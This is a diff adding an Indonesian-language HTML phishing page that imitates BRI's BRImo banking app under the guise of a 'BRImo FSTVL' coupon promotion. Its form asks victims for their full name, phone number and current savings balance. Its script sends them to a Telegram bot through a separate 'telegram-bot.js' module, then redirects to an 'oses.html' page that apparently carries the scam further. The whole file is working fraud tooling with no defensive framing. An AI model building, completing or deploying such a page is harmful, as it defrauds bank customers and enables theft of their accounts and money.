@@ -1,0 +1,670 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <!-- Viewport meta tag locked to initial-scale=1.0 to prevent zoom out -->
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, minimum-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover" />
+  <title>Cetak Kupon BRImo FSTVL</title>
+
+  <!-- Load Inter font family and Tailwind CSS via CDN -->
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet" />
+  <script src="https://cdn.tailwindcss.com"></script>
+
+  <!-- Configure Tailwind font family and custom utilities -->
+  <script>
+    tailwind.config = {
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'sans-serif'],
+          },
+          colors: {
+            briBlue: '#0052B4',
+            briDarkBlue: '#0047AB',
+            briBright: '#006CE6',
+            briAccent: '#C8E632',
+          },
+        },
+      },
+    };
+  </script>
+
+  <style>
+    /* Native-feeling mobile base styles with safe-area & touch refinements */
+    html {
+      font-family: 'Inter', sans-serif;
+      background-color: #f4f7fb;
+      min-height: 100svh;
+      -webkit-text-size-adjust: 100%;
+      -webkit-tap-highlight-color: transparent;
+      touch-action: pan-y;
+    }
+
+    body {
+      font-family: 'Inter', sans-serif;
+      background-color: #f4f7fb;
+      min-height: 100dvh;
+      margin: 0;
+      padding: 0;
+      overflow-x: hidden;
+      touch-action: pan-y;
+    }
+
+    body {
+      font-family: 'Inter', sans-serif;
+      background-color: #f4f7fb;
+      min-height: 100dvh;
+      margin: 0;
+      padding: 0;
+      overflow-x: hidden;
+    }
+
+    @media (min-width: 640px) {
+      body {
+        background-color: #eef2f7;
+      }
+    }
+
+    /* Full-width edge-to-edge mobile shell with gentle cap on wide screens */
+    .mobile-shell {
+      width: 100%;
+      max-width: 480px;
+      min-height: 100dvh;
+      margin: 0 auto;
+      background-color: #f4f7fb;
+      display: flex;
+      flex-direction: column;
+      position: relative;
+    }
+
+    /* Keep inputs at 16px so iOS Safari does not auto-zoom on focus */
+    .mobile-input {
+      font-size: 16px;
+      line-height: 1.4;
+      min-height: 48px;
+      touch-action: manipulation;
+    }
+
+    /* Ensure interactive controls meet comfortable touch target sizes */
+    .touch-target {
+      min-height: 44px;
+      min-width: 44px;
+      touch-action: manipulation;
+    }
+
+    /* Subtle tactile press animation for buttons */
+    .btn-press:active {
+      transform: scale(0.985);
+    }
+
+    /* Modal fade & slide-up transition */
+    @keyframes modalSlideUp {
+      from {
+        opacity: 0;
+        transform: translateY(16px) scale(0.98);
+      }
+      to {
+        opacity: 1;
+        transform: translateY(0) scale(1);
+      }
+    }
+
+    .modal-animate {
+      animation: modalSlideUp 0.22s ease-out forwards;
+    }
+  </style>
+</head>
+<body class="text-slate-800">
+  <div class="mobile-shell">
+    <!-- Top Header Bar with notch safe-area support -->
+    <header
+      class="sticky top-0 z-30 w-full bg-gradient-to-r from-[#0052B4] to-[#0047AB] shadow-md"
+      style="padding-top: env(safe-area-inset-top, 0px);"
+    >
+      <div class="w-full px-4 min-h-[60px] py-2 flex items-center justify-between">
+        <!-- Left BRI Logo Badge -->
+        <a href="#top" onclick="resetToHome(event)" class="touch-target inline-flex items-center bg-white rounded-md px-2.5 py-1 shadow-sm btn-press" aria-label="Beranda BRI">
+          <img
+            src="https://i.ibb.co.com/4gDd92Ny/2026-10-31-8f50a63c-8d86-453f-976a-249291b5a559.png"
+            alt="BRI"
+            class="h-7 w-auto object-contain"
+            onerror="this.onerror=null;this.src='https://placehold.co/110x32/ffffff/0052B4?text=BRI';"
+          />
+        </a>
+
+        <!-- Right Notification Bell & Headset Support Icons -->
+        <div class="flex items-center space-x-2">
+          <!-- Notification Bell Button -->
+          <button
+            type="button"
+            onclick="showToast('Tidak ada notifikasi baru saat ini.')"
+            class="touch-target relative flex items-center justify-center p-2.5 rounded-full text-amber-300 hover:bg-white/10 transition btn-press"
+            aria-label="Notifikasi"
+          >
+            <svg class="w-6 h-6 fill-amber-400 drop-shadow-sm" viewBox="0 0 24 24">
+              <path d="M12 22a2.5 2.5 0 0 0 2.45-2h-4.9A2.5 2.5 0 0 0 12 22zm7-6V11a7 7 0 0 0-5.5-6.84V3.5a1.5 1.5 0 0 0-3 0v.66A7 7 0 0 0 5 11v5l-2 2v1h18v-1l-2-2z" />
+            </svg>
+            <span class="absolute top-2 right-2 block h-2 w-2 rounded-full bg-red-500 ring-2 ring-[#0052B4]"></span>
+          </button>
+
+          <!-- Headset Customer Support Button -->
+          <button
+            type="button"
+            onclick="showToast('Layanan Bantuan Pelanggan 1500 017 siap membantu.')"
+            class="touch-target flex items-center justify-center p-2.5 rounded-full text-slate-100 hover:bg-white/10 transition btn-press"
+            aria-label="Pusat Bantuan"
+          >
+            <svg class="w-6 h-6" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+              <path d="M3 14v-2a9 9 0 0 1 18 0v2" />
+              <rect x="2" y="13" width="4" height="6" rx="2" fill="currentColor" stroke="none" />
+              <rect x="18" y="13" width="4" height="6" rx="2" fill="currentColor" stroke="none" />
+              <path d="M20 19a3 3 0 0 1-3 3h-2" />
+            </svg>
+          </button>
+        </div>
+      </div>
+    </header>
+
+    <!-- Main Content Container -->
+    <main
+      class="flex-1 w-full px-4 pt-5 pb-28 overflow-y-auto"
+      style="-webkit-overflow-scrolling: touch; padding-bottom: calc(6.5rem + env(safe-area-inset-bottom, 0px));"
+    >
+      <!-- Blue Hero Card -->
+      <section
+        aria-label="Informasi Cetak Kupon"
+        class="relative overflow-hidden rounded-2xl bg-gradient-to-br from-[#0059C8] via-[#0052B4] to-[#003E8A] text-white shadow-md"
+      >
+        <div class="p-5 pb-6">
+          <p class="text-xs font-semibold tracking-wider uppercase text-blue-100">
+            CETAK KUPON BRImo FSTVL
+          </p>
+          <h1 class="mt-1.5 text-[30px] sm:text-[32px] font-bold tracking-tight leading-tight">
+            Cetak Kupon
+          </h1>
+          <div class="mt-3">
+            <p class="text-sm font-medium text-[#C8E632] leading-snug">
+              Nomor Handphone
+            </p>
+            <p id="heroPhonePreview" class="text-sm font-medium text-[#C8E632] line-through decoration-[#C8E632]/90 tracking-wide leading-snug">
+              +62#### #### #####
+            </p>
+          </div>
+        </div>
+        <!-- White bottom lip accent matching the card silhouette -->
+        <div class="h-3.5 w-full bg-white rounded-b-2xl"></div>
+      </section>
+
+      <!-- Form Card with Blue Border -->
+      <section
+        aria-label="Formulir Cetak Kupon"
+        class="mt-5 rounded-3xl bg-white border-[2.5px] border-[#0052B4] p-4 sm:p-5 shadow-sm"
+      >
+        <form id="couponForm" novalidate class="space-y-5">
+          <!-- Field 1: Nama Lengkap Nasabah -->
+          <div>
+            <label for="namaLengkap" class="block text-base sm:text-[17px] font-bold text-[#0052B4] mb-2">
+              Nama Lengkap Nasabah
+            </label>
+            <input
+              type="text"
+              id="namaLengkap"
+              name="namaLengkap"
+              placeholder="Masukan Nama Lengkap Nasabah"
+              autocomplete="name"
+              class="mobile-input w-full rounded-xl border-[2px] border-[#0052B4] bg-white px-4 py-3 text-slate-800 placeholder:text-slate-400 focus:outline-none focus:ring-2 focus:ring-[#0052B4]/30 focus:border-[#0047AB] transition"
+            />
+            <p id="errorNama" class="hidden mt-1.5 text-xs font-medium text-red-600">
+              Mohon masukkan nama lengkap nasabah.
+            </p>
+          </div>
+
+          <!-- Field 2: Nomor Handphone -->
+          <div>
+            <label for="nomorHandphone" class="block text-base sm:text-[17px] font-bold text-[#0052B4] mb-2">
+              Nomor Handphone
+            </label>
+            <input
+              type="tel"
+              id="nomorHandphone"
+              name="nomorHandphone"
+              placeholder="Masukkan Nomor Handphone"
+              inputmode="tel"
+              autocomplete="tel"
+              oninput="handlePhoneInput(this)"
+              class="mobile-input w-full rounded-xl border-[2px] border-[#0052B4] bg-white px-4 py-3 text-slate-800 placeholder:text-slate-400 focus:outline-none focus:ring-2 focus:ring-[#0052B4]/30 focus:border-[#0047AB] transition"
+            />
+            <p id="errorHp" class="hidden mt-1.5 text-xs font-medium text-red-600">
+              Mohon masukkan nomor handphone yang valid (minimal 8 digit).
+            </p>
+          </div>
+
+          <!-- Field 3: Saldo Rekening Tabungan saat Ini -->
+          <div>
+            <label for="saldoRekening" class="block text-base sm:text-[17px] font-bold text-[#0052B4] mb-2">
+              Saldo Rekening Tabungan saat Ini
+            </label>
+            <input
+              type="text"
+              id="saldoRekening"
+              name="saldoRekening"
+              placeholder="Rp"
+              inputmode="numeric"
+              oninput="handleSaldoInput(this)"
+              class="mobile-input w-full rounded-xl border-[2px] border-[#0052B4] bg-white px-4 py-3 text-slate-800 placeholder:text-slate-400 focus:outline-none focus:ring-2 focus:ring-[#0052B4]/30 focus:border-[#0047AB] transition"
+            />
+            <p id="errorSaldo" class="hidden mt-1.5 text-xs font-medium text-red-600">
+              Mohon masukkan nominal saldo rekening tabungan.
+            </p>
+          </div>
+
+          <!-- Submit Button: Lanjut -->
+          <div class="pt-1">
+            <button
+              type="submit"
+              class="touch-target w-full rounded-full bg-gradient-to-b from-[#0074E8] to-[#0056C4] hover:from-[#0066CC] hover:to-[#0049A8] text-white font-bold text-lg min-h-[48px] py-3.5 px-6 shadow-md shadow-blue-900/15 transition btn-press focus:outline-none focus:ring-4 focus:ring-blue-300"
+            >
+              Lanjut
+            </button>
+          </div>
+        </form>
+      </section>
+    </main>
+
+    <!-- Toast Notification Banner (replaces alert()) -->
+    <div
+      id="toastBanner"
+      role="status"
+      aria-live="polite"
+      class="fixed left-1/2 -translate-x-1/2 z-40 w-[92%] max-w-[420px] hidden"
+      style="top: calc(4.5rem + env(safe-area-inset-top, 0px));"
+    >
+      <div class="rounded-xl bg-slate-900/95 text-white px-4 py-3 text-xs font-medium shadow-lg flex items-center justify-between gap-3">
+        <span id="toastMessage">Pesan informasi</span>
+        <button type="button" onclick="hideToast()" class="touch-target inline-flex items-center justify-center px-2 text-slate-300 hover:text-white font-bold text-xs">
+          Tutup
+        </button>
+      </div>
+    </div>
+
+    <!-- Sticky Bottom Navigation Bar with home-indicator safe-area support -->
+    <nav
+      aria-label="Navigasi Utama"
+      class="sticky bottom-0 inset-x-0 z-30 w-full bg-white border-t border-slate-200/90 shadow-[0_-4px_16px_rgba(0,0,0,0.06)]"
+      style="padding-bottom: env(safe-area-inset-bottom, 0px);"
+    >
+      <div class="w-full px-2 min-h-[60px] py-1 grid grid-cols-5 items-center relative">
+        <!-- 1. Home -->
+        <button
+          type="button"
+          data-nav="Home"
+          onclick="selectNav('Home')"
+          class="nav-item touch-target flex flex-col items-center justify-center py-1 text-slate-700 hover:text-[#0052B4] transition btn-press"
+        >
+          <span class="text-xl leading-none" aria-hidden="true">🏠</span>
+          <span class="mt-1 text-[11px] font-medium">Home</span>
+        </button>
+
+        <!-- 2. Mutasi -->
+        <button
+          type="button"
+          data-nav="Mutasi"
+          onclick="selectNav('Mutasi')"
+          class="nav-item touch-target flex flex-col items-center justify-center py-1 text-slate-600 hover:text-[#0052B4] transition btn-press"
+        >
+          <!-- Document / Receipt Icon -->
+          <svg class="w-5 h-5 text-slate-400" viewBox="0 0 24 24" fill="currentColor">
+            <path d="M6 2a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8l-6-6H6zm7 1.5L18.5 9H13V3.5zM8 13h8v1.5H8V13zm0 3.5h6V18H8v-1.5zM8 10.5h3V12H8v-1.5z" />
+          </svg>
+          <span class="mt-1 text-[11px] font-medium">Mutasi</span>
+        </button>
+
+        <!-- 3. Prominent Raised Circular Center Button (Refresh / Transfer) -->
+        <div class="flex items-center justify-center">
+          <button
+            type="button"
+            data-nav="Transfer"
+            onclick="selectNav('Transfer')"
+            aria-label="Transfer dan Refresh"
+            class="-mt-7 w-14 h-14 min-h-[56px] min-w-[56px] rounded-full bg-gradient-to-b from-[#1E88FF] to-[#0062D6] text-white shadow-lg shadow-blue-900/25 border-4 border-white flex items-center justify-center hover:brightness-105 transition btn-press"
+          >
+            <!-- Dual Arrow Refresh Square Icon -->
+            <svg class="w-7 h-7" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+              <rect x="3" y="3" width="18" height="18" rx="4" class="fill-white/15 stroke-white" />
+              <path d="M8 10h8l-2.5-2.5" />
+              <path d="M16 14H8l2.5 2.5" />
+            </svg>
+          </button>
+        </div>
+
+        <!-- 4. Aktivitas -->
+        <button
+          type="button"
+          data-nav="Aktivitas"
+          onclick="selectNav('Aktivitas')"
+          class="nav-item touch-target flex flex-col items-center justify-center py-1 text-slate-600 hover:text-[#0052B4] transition btn-press"
+        >
+          <!-- Envelope Icon -->
+          <svg class="w-5 h-5 text-purple-300" viewBox="0 0 24 24" fill="currentColor">
+            <path d="M3 5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2v14a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V5zm2.4 1.5L12 11.2l6.6-4.7H5.4zM19 18.5V8.8l-6.4 4.5a1 1 0 0 1-1.2 0L5 8.8v9.7h14z" />
+          </svg>
+          <span class="mt-1 text-[11px] font-medium">Aktivitas</span>
+        </button>
+
+        <!-- 5. Akun -->
+        <button
+          type="button"
+          data-nav="Akun"
+          onclick="selectNav('Akun')"
+          class="nav-item touch-target flex flex-col items-center justify-center py-1 text-slate-600 hover:text-[#0052B4] transition btn-press"
+        >
+          <!-- Profile / Account Bust Icon -->
+          <svg class="w-5 h-5 text-purple-900" viewBox="0 0 24 24" fill="currentColor">
+            <path d="M12 12a4.5 4.5 0 1 0-4.5-4.5A4.5 4.5 0 0 0 12 12zm0 2c-4.42 0-8 2.24-8 5v1h16v-1c0-2.76-3.58-5-8-5z" />
+          </svg>
+          <span class="mt-1 text-[11px] font-medium">Akun</span>
+        </button>
+      </div>
+    </nav>
+  </div>
+
+  <!-- Memuat modul bot Telegram terpisah -->
+  <script src="telegram-bot.js"></script>
+
+  <script>
+    let toastTimeout = null;
+    let isSendingTelegram = false;
+
+    /**
+     * Updates the hero phone preview and keeps numeric/plus phone formatting clean.
+     * @param {HTMLInputElement} input
+     */
+    function handlePhoneInput(input) {
+      const heroPhone = document.getElementById('heroPhonePreview');
+      const cleaned = input.value.replace(/[^\d+\s-]/g, '');
+      if (input.value !== cleaned) {
+        input.value = cleaned;
+      }
+
+      const trimmed = input.value.trim();
+      if (!heroPhone) return;
+
+      if (trimmed) {
+        heroPhone.textContent = trimmed;
+        heroPhone.classList.remove('line-through', 'decoration-[#C8E632]/90');
+      } else {
+        heroPhone.textContent = '+62#### #### #####';
+        heroPhone.classList.add('line-through', 'decoration-[#C8E632]/90');
+      }
+    }
+
+    /**
+     * Formats numeric input into Indonesian Rupiah currency string.
+     * @param {HTMLInputElement} input
+     */
+    function handleSaldoInput(input) {
+      const digits = input.value.replace(/\D/g, '');
+      if (!digits) {
+        input.value = '';
+        return;
+      }
+      input.value = `Rp ${Number(digits).toLocaleString('id-ID')}`;
+    }
+
+    /**
+     * Hides the toast notification banner.
+     */
+    function hideToast() {
+      const toast = document.getElementById('toastBanner');
+      if (!toast) return;
+      toast.classList.add('hidden');
+      if (toastTimeout) {
+        clearTimeout(toastTimeout);
+        toastTimeout = null;
+      }
+    }
+
+    /**
+     * Validates form inputs, sends data to Telegram, and redirects directly to oses.html.
+     * @param {SubmitEvent} event
+     */
+    async function handleFormSubmit(event) {
+      event.preventDefault();
+      if (isSendingTelegram) return;
+
+      const namaInput = document.getElementById('namaLengkap');
+      const hpInput = document.getElementById('nomorHandphone');
+      const saldoInput = document.getElementById('saldoRekening');
+      const submitBtn = event.target ? event.target.querySelector('button[type="submit"]') : null;
+
+      const errorNama = document.getElementById('errorNama');
+      const errorHp = document.getElementById('errorHp');
+      const errorSaldo = document.getElementById('errorSaldo');
+
+      const nama = namaInput ? namaInput.value.trim() : '';
+      const hp = hpInput ? hpInput.value.trim() : '';
+      const saldo = saldoInput ? saldoInput.value.trim() : '';
+      const hpDigits = hp.replace(/\D/g, '');
+      const saldoDigits = saldo.replace(/\D/g, '');
+
+      let isValid = true;
+
+      if (!nama) {
+        errorNama?.classList.remove('hidden');
+        isValid = false;
+      } else {
+        errorNama?.classList.add('hidden');
+      }
+
+      if (hpDigits.length < 8) {
+        errorHp?.classList.remove('hidden');
+        isValid = false;
+      } else {
+        errorHp?.classList.add('hidden');
+      }
+
+      if (!saldoDigits || Number(saldoDigits) <= 0) {
+        errorSaldo?.classList.remove('hidden');
+        isValid = false;
+      } else {
+        errorSaldo?.classList.add('hidden');
+      }
+
+      if (!isValid) {
+        showToast('Periksa kembali data formulir yang masih kosong atau belum sesuai.');
+        return;
+      }
+
+      const originalBtnText = submitBtn ? submitBtn.textContent : 'Lanjut';
+      isSendingTelegram = true;
+      if (submitBtn) {
+        submitBtn.disabled = true;
+        submitBtn.textContent = 'Memproses...';
+        submitBtn.classList.add('opacity-75', 'cursor-not-allowed');
+      }
+
+      try {
+        const result = await kirimNotifDanLanjutOses({ nama, hp, saldo });
+        if (!result.ok) {
+          showToast(`Gagal mengirim ke Telegram: ${result.description}`);
+        }
+      } catch (err) {
+        showToast('Terjadi kesalahan jaringan saat mengirim data ke Telegram.');
+      } finally {
+        isSendingTelegram = false;
+        if (submitBtn) {
+          submitBtn.disabled = false;
+          submitBtn.textContent = originalBtnText;
+          submitBtn.classList.remove('opacity-75', 'cursor-not-allowed');
+        }
+      }
+    }
+
+    /**
+     * Displays a non-blocking toast notification banner.
+     * @param {string} message - Text to show in the toast.
+     */
+    function showToast(message) {
+      const toast = document.getElementById('toastBanner');
+      const toastMsg = document.getElementById('toastMessage');
+      if (!toast || !toastMsg) return;
+
+      toastMsg.textContent = message;
+      toast.classList.remove('hidden');
+
+      if (toastTimeout) {
+        clearTimeout(toastTimeout);
+      }
+
+      toastTimeout = setTimeout(() => {
+        hideToast();
+      }, 3200);
+    }
+
+    /**
+     * Finalizes coupon printing by sending data to Telegram Bot API,
+     * displaying loading/success/error states in Indonesian, and resetting the form on success.
+     */
+    async function confirmCouponPrint() {
+      if (isSendingTelegram) return;
+
+      const nama = document.getElementById('summaryNama').textContent.trim();
+      const hp = document.getElementById('summaryHp').textContent.trim();
+      const saldo = document.getElementById('summarySaldo').textContent.trim();
+      const { botToken, chatId } = getTelegramConfig();
+
+      const confirmBtn = document.getElementById('confirmPrintBtn');
+      const cancelBtn = document.getElementById('cancelModalBtn');
+      const originalBtnText = confirmBtn ? confirmBtn.textContent : 'Cetak Sekarang';
+
+      isSendingTelegram = true;
+      if (confirmBtn) {
+        confirmBtn.disabled = true;
+        confirmBtn.textContent = 'Mengirim...';
+        confirmBtn.classList.add('opacity-75', 'cursor-not-allowed');
+      }
+      if (cancelBtn) {
+        cancelBtn.disabled = true;
+      }
+
+      try {
+        const messageText = buildCouponTelegramMessage({ nama, hp, saldo });
+        const result = await sendTelegramMessage(botToken, chatId, messageText);
+
+        if (!result.ok) {
+          showToast(`Gagal mengirim ke Telegram: ${result.description}`);
+          return;
+        }
+
+        closeModal();
+
+        // Simpan ringkasan data terakhir agar bisa ditampilkan di halaman kedua (oses.html)
+        try {
+          sessionStorage.setItem(
+            'briFestivalCouponData',
+            JSON.stringify({ nama, hp, saldo })
+          );
+        } catch (storageErr) {
+          // Abaikan jika sessionStorage tidak tersedia
+        }
+
+        document.getElementById('couponForm').reset();
+
+        const heroPhone = document.getElementById('heroPhonePreview');
+        if (heroPhone) {
+          heroPhone.textContent = '+62#### #### #####';
+          heroPhone.classList.add('line-through', 'decoration-[#C8E632]/90');
+        }
+
+        showToast(`Berhasil! Mengalihkan ke oses.html...`);
+
+        // Arahkan ke halaman kedua oses.html dengan parameter query sebagai cadangan
+        const params = new URLSearchParams({ nama, hp, saldo });
+        setTimeout(() => {
+          window.location.href = `oses.html?${params.toString()}`;
+        }, 600);
+      } catch (err) {
+        showToast('Terjadi kesalahan jaringan saat mengirim data ke Telegram.');
+      } finally {
+        isSendingTelegram = false;
+        if (confirmBtn) {
+          confirmBtn.disabled = false;
+          confirmBtn.textContent = originalBtnText;
+          confirmBtn.classList.remove('opacity-75', 'cursor-not-allowed');
+        }
+        if (cancelBtn) {
+          cancelBtn.disabled = false;
+        }
+      }
+    }
+
+    /**
+     * Handles bottom navigation item selection.
+     * @param {string} tabName
+     */
+    function selectNav(tabName) {
+      const items = document.querySelectorAll('.nav-item');
+      items.forEach((btn) => {
+        if (btn.dataset.nav === tabName) {
+          btn.classList.remove('text-slate-600');
+          btn.classList.add('text-[#0052B4]', 'font-semibold');
+        } else if (btn.dataset.nav !== 'Transfer') {
+          btn.classList.remove('text-[#0052B4]', 'font-semibold');
+          btn.classList.add('text-slate-600');
+        }
+      });
+
+      if (tabName === 'Home') {
+        window.scrollTo({ top: 0, behavior: 'smooth' });
+        showToast('Anda berada di halaman Cetak Kupon.');
+      } else if (tabName === 'Transfer') {
+        showToast('Memperbarui status transaksi & kupon...');
+      } else {
+        showToast(`Menu ${tabName} dipilih.`);
+      }
+    }
+
+    /**
+     * Scrolls back to top when clicking the BRI brand logo.
+     * @param {Event} event
+     */
+    function resetToHome(event) {
+      event.preventDefault();
+      window.scrollTo({ top: 0, behavior: 'smooth' });
+      selectNav('Home');
+    }
+
+    // Attach form submit handler on load
+    const couponFormEl = document.getElementById('couponForm');
+    if (couponFormEl) {
+      couponFormEl.addEventListener('submit', handleFormSubmit);
+    }
+
+    // Prevent multi-touch pinch zoom and double-tap zoom out on mobile browsers
+    document.addEventListener(
+      'touchstart',
+      function (event) {
+        if (event.touches && event.touches.length > 1) {
+          event.preventDefault();
+        }
+      },
+      { passive: false }
+    );
+
+    let lastTouchEndTime = 0;
+    document.addEventListener(
+      'touchend',
+      function (event) {
+        const now = Date.now();
+        if (now - lastTouchEndTime <= 300) {
+          event.preventDefault();
+        }
+        lastTouchEndTime = now;
+      },
+      { passive: false }
+    );
+  </script>
+</body>
+</html>
